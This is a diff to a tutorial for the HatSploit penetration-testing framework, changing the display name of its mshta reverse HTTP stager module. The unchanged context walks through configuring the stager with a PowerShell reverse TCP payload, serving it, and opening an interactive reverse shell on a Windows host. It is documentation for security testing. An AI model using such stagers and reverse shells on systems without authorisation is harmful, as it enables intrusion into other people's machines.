@@ -7,7 +7,7 @@ So, let's use `exploit/windows/stager/mshta_reverse_http` module to start server
 ```
 (hsf)> use exploit/windows/stager/mshta_reverse_http
 [*] Using default payload windows/generic/powershell_reverse_tcp...
-(hsf: exploit: Windows Mshta Reverse HTTP Stager)> show options
+(hsf: exploit: Windows mshta.exe Reverse HTTP Stager)> show options
  
 Module Options (exploit/windows/stager/mshta_reverse_http):
  
@@ -28,7 +28,7 @@ Payload Options (windows/generic/powershell_reverse_tcp):
     LHOST     192.168.2.110    yes         Local host.    
     LPORT     8888             yes         Local port.
 
-(hsf: exploit: Windows Mshta Reverse HTTP Stager)>
+(hsf: exploit: Windows mshta.exe Reverse HTTP Stager)>
 ```
 
 Lucky, as you can see, we use `windows/generic/powershell_reverse_tcp` pre-configured by the module payload. This payload will be sent by the module to establish a PowerShell reverse tcp shell with our HatSploit, and we'll get the session opened.
@@ -38,7 +38,7 @@ Now we should just execute the `run` command to start our http server and wait f
 After this command executed, we will get the session.
 
 ```
-(hsf: exploit: Windows Mshta Reverse HTTP Stager)> run
+(hsf: exploit: Windows mshta.exe Reverse HTTP Stager)> run
 [*] Configuring windows/generic/powershell_reverse_tcp payload...
 [*] Generating payload...
 [*] Starting http server on port 8080...
@@ -54,12 +54,13 @@ After this command executed, we will get the session.
 [*] Connecting to 192.168.2.114...
 [*] Establishing connection...
 [+] Session 0 opened!
+(hsf: exploit: Windows mshta.exe Reverse HTTP Stager)>
 ```
 
 Let's check that this works correctly. I'll spawn an interactive connection with the session we obtained after the payload executed.
 
 ```
-(hsf: exploit: Windows Mshta Reverse HTTP Stager)> sessions -l
+(hsf: exploit: Windows mshta.exe Reverse HTTP Stager)> sessions -l
  
 Opened Sessions (windows):
  
@@ -67,7 +68,7 @@ Opened Sessions (windows):
     --    ----     ----             ----    
     0     shell    192.168.2.114    8888    
  
-(hsf: exploit: Windows Mshta Reverse HTTP Stager)> sessions -i windows 0
+(hsf: exploit: Windows mshta.exe Reverse HTTP Stager)> sessions -i windows 0
 [*] Interacting with session 0...
 [+] Interactive connection spawned!
 [i] Type commands below.
